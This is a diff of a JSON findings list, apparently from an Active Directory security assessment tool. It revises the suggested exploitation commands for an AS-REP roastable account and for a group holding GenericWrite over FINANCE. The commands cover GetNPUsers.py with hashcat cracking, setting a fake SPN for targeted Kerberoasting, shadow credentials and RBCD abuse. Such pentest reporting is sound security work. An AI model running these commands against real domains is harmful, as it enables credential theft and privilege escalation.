@@ -21,14 +21,14 @@
   "title": "Non-obviously-privileged principal holds DCSync rights"
  },
  {
-  "command": "GetNPUsers.py DOMAIN/ -usersfile users.txt -no-pass -dc-ip <dc>   # then: hashcat -m 18200 asrep.txt wordlist.txt   (target: ASREP_USER@CORP.LOCAL)",
+  "command": "GetNPUsers.py DOMAIN/ASREP_USER -no-pass -dc-ip <dc> -format hashcat -outputfile asrep.txt   # then: hashcat -m 18200 asrep.txt wordlist.txt   (target: ASREP_USER@CORP.LOCAL)",
   "detail": "ASREP_USER@CORP.LOCAL has 'Do not require Kerberos preauthentication' set, so you can request an AS-REP for it with no credentials at all and crack it offline.",
   "severity": "high",
   "target": "user ASREP_USER@CORP.LOCAL",
   "title": "AS-REP roastable account (no Kerberos preauth)"
  },
  {
-  "command": "For a user target, write a shadow credential (certipy shadow auto) to get a cert-backed logon without ever knowing the password. For a group target, add <any-domain-user> as a member. For a computer target, write RBCD (msDS-AllowedToActOnBehalfOfOtherIdentity) to impersonate any user on it.",
+  "command": "For a user target, either write a shadow credential (certipy shadow auto) for a cert-backed logon without knowing the password, or do a targeted Kerberoast: set a fake SPN on FINANCE@CORP.LOCAL (targetedKerberoast.py, or bloodyAD set object FINANCE@CORP.LOCAL servicePrincipalName -v http/x), request and crack its ticket, then clear the SPN. For a group target, add <any-domain-user> as a member. For a computer target, write RBCD (msDS-AllowedToActOnBehalfOfOtherIdentity) to impersonate any user on it.",
   "detail": "DOMAIN USERS@CORP.LOCAL (every authenticated user, effectively) holds GenericWrite on FINANCE@CORP.LOCAL. any domain user can write to most attributes of FINANCE@CORP.LOCAL.",
   "severity": "high",
   "target": "OU FINANCE@CORP.LOCAL",
